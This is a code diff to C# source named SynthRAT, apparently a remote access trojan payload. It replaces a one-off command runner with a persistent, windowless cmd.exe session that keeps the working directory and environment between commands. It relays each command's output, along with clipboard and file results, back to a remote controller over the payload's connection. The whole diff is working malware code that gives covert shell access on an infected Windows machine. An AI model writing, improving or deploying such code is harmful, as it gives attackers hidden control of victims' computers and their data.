@@ -24,6 +24,12 @@ namespace SynthRAT
         private readonly object _writeLock = new();
         private volatile bool _running = true;
 
+        // ── Persistent shell session ─────────────────────────────────────────
+        private System.Diagnostics.Process? _shellProcess;
+        private readonly object _shellLock = new();
+        private string _shellWorkingDir = "";
+        private long _shellCmdCounter = 0;
+
         // ── Win32 clipboard P/Invoke ─────────────────────────────────────
         [DllImport("user32.dll", SetLastError = true)]
         private static extern bool OpenClipboard(IntPtr hWndNewOwner);
@@ -103,7 +109,9 @@ namespace SynthRAT
                 case "clipboard_get": await SendAsync("CLIPBOARD_GET|" + ClipboardGet()); break;
                 case "clipboard_set": await SendAsync("CLIPBOARD_SET|" + ClipboardSet(args)); break;
                 case "shell":
-                case "exec":          await SendAsync("SHELL|" + Shell(args)); break;
+                case "exec":          await HandleShellAsync(args); break;
+                case "shell_kill":    ShellKill(); await SendAsync("SHELL_KILLED|{\"success\":true}"); break;
+                case "shell_cd":      await HandleShellAsync($"cd /d \"{args}\""); break;
                 default:              await SendAsync("UNKNOWN_CMD|" + cmd); break;
             }
         }
@@ -141,7 +149,181 @@ namespace SynthRAT
             }
             catch (Exception e) { await SendAsync($"FILE_GET|{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"); }
         }
+        // ═══════════════════════════════════════════════════════════════════════
+//  STATEFUL SHELL SESSION
+//  - One persistent cmd.exe per payload
+//  - cd persists across commands
+//  - Environment variable changes (set X=Y) persist
+//  - Output is bounded by an end-of-output marker
+// ═══════════════════════════════════════════════════════════════════════
 
+private void EnsureShellProcess()
+{
+    lock (_shellLock)
+    {
+        if (_shellProcess != null && !_shellProcess.HasExited) return;
+
+        try { _shellProcess?.Kill(); } catch { }
+        try { _shellProcess?.Dispose(); } catch { }
+
+        // Windows path for cmd.exe — works on all Windows versions
+        var shellPath = Path.Combine(
+            Environment.GetFolderPath(Environment.SpecialFolder.System),
+            "cmd.exe");
+
+        var psi = new System.Diagnostics.ProcessStartInfo
+        {
+            FileName = shellPath,
+            RedirectStandardInput = true,
+            RedirectStandardOutput = true,
+            RedirectStandardError = true,
+            UseShellExecute = false,
+            CreateNoWindow = true,
+            StandardOutputEncoding = Encoding.UTF8,
+            StandardErrorEncoding = Encoding.UTF8,
+            WorkingDirectory = _shellWorkingDir,
+        };
+
+        // Disable "echo" so our marker only appears once
+        psi.Arguments = "/Q /K chcp 65001 > nul & prompt $P$G$S";
+
+        _shellProcess = System.Diagnostics.Process.Start(psi)
+            ?? throw new Exception("Failed to start cmd.exe");
+
+        // Drain initial banner output so the first command's output is clean
+        try { _shellProcess.StandardOutput.ReadLine(); } catch { }
+        try { _shellProcess.StandardError.ReadLine(); } catch { }
+    }
+}
+
+private async Task HandleShellAsync(string command)
+{
+    if (string.IsNullOrWhiteSpace(command))
+    {
+        await SendAsync("SHELL|{\"success\":false,\"error\":\"empty command\"}");
+        return;
+    }
+
+    try
+    {
+        EnsureShellProcess();
+    }
+    catch (Exception e)
+    {
+        await SendAsync($"SHELL|{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}");
+        return;
+    }
+
+    lock (_shellLock)
+    {
+        _shellCmdCounter++;
+    }
+    var marker = $"__SYNTHRAT_END_{_shellCmdCounter}__";
+
+    try
+    {
+        var stdout = new StringBuilder();
+        var stderr = new StringBuilder();
+
+        // Special handling: `cd` needs no output and no marker — but it
+        // changes working dir, so we capture and forward it anyway.
+        var shell = _shellProcess!;
+
+        // Write the command + marker
+        shell.StandardInput.WriteLine(command);
+        shell.StandardInput.WriteLine($"echo {marker}");
+        shell.StandardInput.Flush();
+
+        // Read stdout until marker
+        var readTask = Task.Run(() =>
+        {
+            while (true)
+            {
+                var line = shell.StandardOutput.ReadLine();
+                if (line == null) break;
+                if (line.Trim() == marker) break;
+                stdout.AppendLine(line);
+            }
+        });
+
+        // Also read stderr in parallel — read a bounded amount, timed out
+        // We can't easily know when stderr is "done", so cap at ~64KB or
+        // short timeout.
+        var errTask = Task.Run(() =>
+        {
+            try
+            {
+                var buf = new char[8192];
+                var deadline = DateTime.UtcNow.AddMilliseconds(500);
+                while (DateTime.UtcNow < deadline)
+                {
+                    if (shell.StandardError.Peek() >= 0)
+                    {
+                        var n = shell.StandardError.Read(buf, 0, buf.Length);
+                        if (n > 0) stderr.Append(buf, 0, n);
+                    }
+                    else
+                    {
+                        Thread.Sleep(10);
+                    }
+                }
+            }
+            catch { }
+        });
+
+        await Task.WhenAny(readTask, Task.Delay(30_000));
+        await Task.WhenAny(errTask, Task.Delay(1_000));
+
+        var combined = stdout.ToString();
+        if (stderr.Length > 0)
+            combined += stderr.ToString();
+
+        // Trim trailing newline
+        if (combined.EndsWith("\r\n")) combined = combined[..^2];
+        else if (combined.EndsWith("\n")) combined = combined[..^1];
+
+        // Special post-processing: if the command was `cd` and it succeeded,
+        // update _shellWorkingDir from the next prompt. Best-effort.
+        if (command.TrimStart().StartsWith("cd", StringComparison.OrdinalIgnoreCase))
+        {
+            try
+            {
+                // Send a `cd` with no args to get the current directory
+                shell.StandardInput.WriteLine("cd");
+                shell.StandardInput.WriteLine($"echo {marker}_DIR");
+                shell.StandardInput.Flush();
+                while (true)
+                {
+                    var line = shell.StandardOutput.ReadLine();
+                    if (line == null) break;
+                    if (line.Trim() == $"{marker}_DIR") break;
+                    if (!string.IsNullOrWhiteSpace(line))
+                        _shellWorkingDir = line.Trim();
+                }
+            }
+            catch { }
+        }
+
+        // Send output back
+        await SendAsync(
+            $"SHELL|{{\"success\":true,\"output\":\"{Escape(combined)}\",\"cwd\":\"{Escape(_shellWorkingDir)}\"}}");
+    }
+    catch (Exception e)
+    {
+        await SendAsync($"SHELL|{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}");
+    }
+}
+
+private void ShellKill()
+{
+    lock (_shellLock)
+    {
+        try { _shellProcess?.Kill(); } catch { }
+        try { _shellProcess?.Dispose(); } catch { }
+        _shellProcess = null;
+        _shellWorkingDir = "";
+    }
+}
         private static string Escape(string s) =>
             s.Replace("\\", "\\\\").Replace("\"", "\\\"").Replace("\r", "").Replace("\n", "\\n");
 
@@ -1139,30 +1321,12 @@ namespace SynthRAT
             catch (Exception e) { return $"{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"; }
         }
 
-        private static string Shell(string command)
-        {
-            try
-            {
-                var psi = new System.Diagnostics.ProcessStartInfo
-                {
-                    FileName = "cmd.exe",
-                    Arguments = "/c " + command,
-                    RedirectStandardOutput = true,
-                    RedirectStandardError = true,
-                    UseShellExecute = false,
-                    CreateNoWindow = true,
-                };
-                using var p = System.Diagnostics.Process.Start(psi)!;
-                var output = p.StandardOutput.ReadToEnd() + p.StandardError.ReadToEnd();
-                p.WaitForExit(30_000);
-                return $"{{\"success\":true,\"output\":\"{Escape(output)}\"}}";
-            }
-            catch (Exception e) { return $"{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"; }
-        }
+       
 
         public void Dispose()
         {
             _running = false;
+            ShellKill();
             try { _writer?.Dispose(); } catch { }
             try { _reader?.Dispose(); } catch { }
             try { _tcp?.Close(); } catch { }
